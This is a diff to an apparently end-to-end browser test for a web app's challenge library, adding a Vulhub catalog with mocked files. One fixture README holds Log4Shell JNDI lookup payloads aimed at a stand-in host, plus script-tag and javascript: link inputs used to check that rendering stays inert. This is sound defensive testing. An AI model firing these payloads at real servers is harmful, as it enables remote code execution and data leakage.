@@ -11,6 +11,11 @@
 //   - an organization's repositories are listed and one imports whole
 //   - when GitHub can't be reached directly, requests go through the site's
 //     proxy; a spent allowance says when it resets and offers a token
+//   - Vulhub: its catalog comes from environments.toml on the raw host (no
+//     API call), filters by product, CVE and tag, shows an environment's
+//     README (code, pictures from the raw host, nothing parsed as HTML) and
+//     imports its compose file without the screenshots; when the API is out
+//     of allowance the compose file and README still import from the raw host
 //   - the catalog's entries are there, and the CTF tab links to the library
 //   - the real proxy (serve.mjs) relays raw.githubusercontent.com (LIVE=1;
 //     in a cloud session also set NODE_USE_ENV_PROXY=1)
@@ -84,6 +89,62 @@ const REPOS = {
 		"docker-compose.yml": ["services:\n  a:\n    image: alpine:3.20\n    command: sleep infinity\n"],
 	},
 };
+const VULHUB_TOML = `tags = [
+    # Vulnerability type
+    "RCE", "SQL Injection",
+    "Webserver", # Application type
+]
+
+[[environment]]
+name = "Apache Log4j2 Lookup JNDI Injection"
+cve = ["CVE-2021-44228"]
+app = "Apache Log4j"
+path = "log4j/CVE-2021-44228"
+dockerfile = {"vulhub/solr:8.11.0" = "base/solr/8.11.0"}
+tags = ["RCE"]
+
+[[environment]]
+name = "Nginx Filename Logic Vulnerability"
+cve = ["CVE-2013-4547", "CVE-2013-0000"]
+app = "Nginx"
+path = "nginx/CVE-2013-4547"
+dockerfile = {}
+tags = ["Webserver", "Path Traversal"]
+`;
+const LOG4J_README = `# Apache Log4j2 lookup feature JNDI injection (CVE-2021-44228)
+
+[中文版本(Chinese version)](README.zh-cn.md)
+
+Apache Log4j 2 is an **upgrade** to Log4j. See https://logging.apache.org/log4j/2.x/security.html
+
+## Exploit
+
+Put the payload \`\${jndi:dns://\${sys:java.version}.example.com}\` in the action:
+
+\`\`\`
+GET /solr/admin/cores?action=\${jndi:ldap://\${sys:java.version}.example.com} HTTP/1.1
+Host: your-ip:8983
+\`\`\`
+
+![](1.png)
+
+- one <script>alert(1)</script>
+- [two](javascript:alert(1))
+`;
+REPOS["vulhub/vulhub"] = {
+	"environments.toml": [VULHUB_TOML],
+	"README.md": ["# Vulhub\n"],
+	"log4j/CVE-2021-44228/docker-compose.yml": ["version: '2'\nservices:\n solr:\n   image: vulhub/solr:8.11.0\n   ports:\n    - \"8983:8983\"\n    - \"5005:5005\"\n"],
+	"log4j/CVE-2021-44228/README.md": [LOG4J_README],
+	"log4j/CVE-2021-44228/README.zh-cn.md": ["# Apache Log4j2 JNDI 注入漏洞\n\n中文\n"],
+	"log4j/CVE-2021-44228/1.png": ["\u0089PNG fake"],
+	"nginx/CVE-2013-4547/docker-compose.yml": ["services:\n  nginx:\n    image: vulhub/nginx:1.4.2\n    volumes:\n      - ./www:/usr/share/nginx/html\n"],
+	"nginx/CVE-2013-4547/www/index.html": ["<h1>hi</h1>\n"],
+	"nginx/CVE-2013-4547/README.md": ["# Nginx\n"],
+};
+
+REPOS["acme/vulhub"] = REPOS["vulhub/vulhub"];
+
 // The big one: its full listing is truncated, so it's browsed by folder.
 REPOS["acme/big"] = Object.fromEntries(Object.entries(REPOS["acme/ctf"]).map(([p, v]) => [p.replace(/^2024\//, "ctfs/acme/"), v]));
 
@@ -117,7 +178,7 @@ function treeOf(repo, root = "") {
 }
 const treeShas = new Map();
 const api = { calls: [], viaProxy: [] };
-let blockDirect = false, rateLimited = false;
+let blockDirect = false, rateLimited = false, apiLimited = false;
 
 function answerApi(path) {
 	let m;
@@ -160,7 +221,7 @@ async function github(route, proxied) {
 	const host = rest.split("/")[0], path = rest.slice(host.length + 1);
 	if (route.request().method() === "OPTIONS") return route.fulfill({ status: 204, headers: { ...CORS, "access-control-allow-headers": "authorization, accept" } });
 	if (!proxied && blockDirect) return route.abort("blockedbyclient");
-	if (rateLimited) return route.fulfill({ status: 403, headers: { ...CORS, "x-ratelimit-remaining": "0", "x-ratelimit-reset": String(Math.floor(Date.now() / 1000) + 1800), "content-type": "application/json" }, body: '{"message":"API rate limit exceeded"}' });
+	if (rateLimited || apiLimited && host === "api.github.com") return route.fulfill({ status: 403, headers: { ...CORS, "x-ratelimit-remaining": "0", "x-ratelimit-reset": String(Math.floor(Date.now() / 1000) + 1800), "content-type": "application/json" }, body: '{"message":"API rate limit exceeded"}' });
 	(proxied ? api.viaProxy : api.calls).push(`${host}/${path}`);
 	if (host === "api.github.com") {
 		const body = answerApi(path);
@@ -189,7 +250,7 @@ await page.waitForSelector("dialog .cm-content");
 await page.click("dialog .configview button:has-text('Browse challenges')");
 await page.waitForSelector("dialog .library");
 const sources = await page.$$eval("dialog .library .sources li button strong", (els) => els.map((e) => e.textContent));
-check("catalog lists the repositories", ["Google CTF", "kCTF templates", "redpwnCTF 2021", "TJCTF 2024", "CyberRangeCZ library", "CTF Archives"].every((t) => sources.includes(t)), sources.join(", "));
+check("catalog lists the repositories", ["Google CTF", "kCTF templates", "redpwnCTF 2021", "TJCTF 2024", "CyberRangeCZ library", "Vulhub", "CTF Archives"].every((t) => sources.includes(t)), sources.join(", "));
 
 let r;
 const open = async (text) => {
@@ -303,6 +364,72 @@ await page.click("dialog .library .items button[data-path='range-one']");
 await waitImported();
 check("organization: a repository imports whole", /# Source: acme\/range-one/.test(await yaml()));
 
+// --- Vulhub -------------------------------------------------------------------
+await page.evaluate(() => { const s = window.webrange.settings; s.challengeLibrary = null; s.browsing = false; s.render(); });
+await page.click("dialog .configview button:has-text('Browse challenges')");
+let apiBefore = api.calls.filter((c) => c.startsWith("api.github.com/")).length;
+await page.click("dialog .library .sources button[data-source='Vulhub']");
+await page.waitForSelector("dialog .library .items.vulhub button[data-path]");
+r = await rows();
+check("Vulhub: environments listed from environments.toml", JSON.stringify(r) === JSON.stringify(["log4j/CVE-2021-44228", "nginx/CVE-2013-4547"]), JSON.stringify(r));
+check("…with no API call", api.calls.filter((c) => c.startsWith("api.github.com/")).length === apiBefore && api.calls.includes("raw.githubusercontent.com/vulhub/vulhub/HEAD/environments.toml"));
+await page.fill("dialog .library .filter", "2013-4547");
+check("Vulhub: filter by CVE", JSON.stringify(await rows()) === JSON.stringify(["nginx/CVE-2013-4547"]));
+await page.fill("dialog .library .filter", "log4j");
+check("Vulhub: filter by product", JSON.stringify(await rows()) === JSON.stringify(["log4j/CVE-2021-44228"]));
+await page.fill("dialog .library .filter", "");
+await page.selectOption("dialog .library select.tag", "Webserver");
+check("Vulhub: filter by tag", JSON.stringify(await rows()) === JSON.stringify(["nginx/CVE-2013-4547"]));
+await page.selectOption("dialog .library select.tag", "");
+await page.screenshot({ path: `${shots}library-vulhub.png` });
+await page.click("dialog .library .items button[data-path='log4j/CVE-2021-44228']");
+await page.waitForSelector("dialog .library .readme h3");
+const readme = await page.evaluate(() => {
+	const el = document.querySelector("dialog .library .readme");
+	return { h: el.querySelector("h3")?.textContent, pre: el.querySelector("pre")?.textContent, img: el.querySelector("img")?.getAttribute("src"),
+		scripts: el.querySelectorAll("script").length, js: [...el.querySelectorAll("a")].some((a) => /^javascript:/i.test(a.getAttribute("href") ?? "")),
+		zh: el.querySelector("a")?.getAttribute("href"), strong: el.querySelector("strong")?.textContent, text: el.textContent };
+});
+check("Vulhub: README rendered", readme.h === "Apache Log4j2 lookup feature JNDI injection (CVE-2021-44228)" && /GET \/solr\/admin\/cores\?action=\$\{jndi:ldap/.test(readme.pre) && readme.strong === "upgrade", JSON.stringify(readme));
+check("…pictures from the raw host, links to GitHub", readme.img === "https://raw.githubusercontent.com/vulhub/vulhub/HEAD/log4j/CVE-2021-44228/1.png" && readme.zh === "https://github.com/vulhub/vulhub/blob/HEAD/log4j/CVE-2021-44228/README.zh-cn.md", JSON.stringify(readme));
+check("…and no HTML or javascript: links from it", readme.scripts === 0 && !readme.js && /<script>alert\(1\)<\/script>/.test(readme.text));
+await page.screenshot({ path: `${shots}library-vulhub-readme.png` });
+await page.click("dialog .library .envbar button:has-text('中文')");
+await page.waitForFunction(() => /JNDI 注入/.test(document.querySelector("dialog .library .readme h3")?.textContent ?? ""));
+check("Vulhub: Chinese README on request", true);
+await page.click("dialog .library .envbar button:has-text('English')");
+await page.waitForFunction(() => /lookup feature/.test(document.querySelector("dialog .library .readme h3")?.textContent ?? ""));
+await page.click("dialog .library .envbar button:has-text('Import')");
+await waitImported();
+y = await yaml();
+check("Vulhub: environment imported", /# Source: vulhub\/vulhub\/log4j\/CVE-2021-44228/.test(y) && /# Imported from docker-compose/.test(y) && /image: vulhub\/solr:8\.11\.0/.test(y), y.slice(0, 500));
+const fetched = api.calls.slice(api.calls.findIndex((c) => c.startsWith("api.github.com/repos/vulhub/vulhub/git/trees/")));
+check("…without its screenshots", fetched.some((c) => c.endsWith("/docker-compose.yml")) && !fetched.some((c) => c.endsWith("/1.png")), JSON.stringify(fetched));
+check("…and with no errors", (await page.evaluate(() => window.webrange.settings.parsed.problems.filter((p) => p.severity === "error").length)) === 0);
+// Back to the list: filter kept. The API's allowance spent: compose + README from the raw host.
+await page.click("dialog .configview button:has-text('Browse challenges')");
+await page.waitForSelector("dialog .library .readme");
+await page.click("dialog .library .head .back");
+await page.waitForSelector("dialog .library .items.vulhub");
+check("Vulhub: back to the list", JSON.stringify(await rows()) === JSON.stringify(["log4j/CVE-2021-44228", "nginx/CVE-2013-4547"]));
+// A copy of Vulhub whose listing isn't cached, with the API's allowance spent.
+apiLimited = true;
+await page.evaluate(async () => {
+	const { LIBRARY } = await import("/src/import/library.js");
+	LIBRARY.push({ title: "Vulhub copy", vulhub: "acme/vulhub", formats: "docker-compose", about: "test" });
+	const s = window.webrange.settings; s.challengeLibrary = null; s.browsing = false; s.render();
+});
+await page.click("dialog .configview button:has-text('Browse challenges')");
+await page.click("dialog .library .sources button[data-source='Vulhub copy']");
+await page.click("dialog .library .items button[data-path='nginx/CVE-2013-4547']");
+await page.waitForSelector("dialog .library .readme h3");
+await page.click("dialog .library .envbar button:has-text('Import')");
+await waitImported();
+y = await yaml();
+const banner = await page.textContent("dialog .imported");
+check("Vulhub without API allowance: compose imported from the raw host", /image: vulhub\/nginx:1\.4\.2/.test(y) && /Only docker-compose\.yml and README\.md were fetched/.test(banner), banner);
+apiLimited = false;
+
 // --- the CTF tab links here ---------------------------------------------------
 await page.click("dialog nav [data-section=ctf]");
 await page.click("dialog button.link:has-text('browse ready-made challenges')");
@@ -312,6 +439,10 @@ check("× goes back to the editor", await page.isVisible("dialog .configview .cm
 
 // --- the real proxy relays GitHub's raw host ----------------------------------
 if (process.env.LIVE) {
+	const { parseToml } = await import("../src/import/vulhub.js");
+	const live = await fetch("https://raw.githubusercontent.com/vulhub/vulhub/HEAD/environments.toml");
+	const envs = live.ok ? parseToml(await live.text()).environment : [];
+	check("LIVE Vulhub's environments.toml parses", envs?.length > 250 && envs.every((e) => e.path && e.name), `${live.status} ${envs?.length}`);
 	const res = await fetch(`http://localhost:${port}/_registry/raw.githubusercontent.com/google/kctf/v1/dist/challenge-templates/pwn/challenge.yaml`);
 	const t = await res.text();
 	check("serve.mjs proxy relays raw.githubusercontent.com with CORS", res.ok && /kind: Challenge/.test(t) && res.headers.get("access-control-allow-origin") === "*", `${res.status} ${t.slice(0, 80)}`);
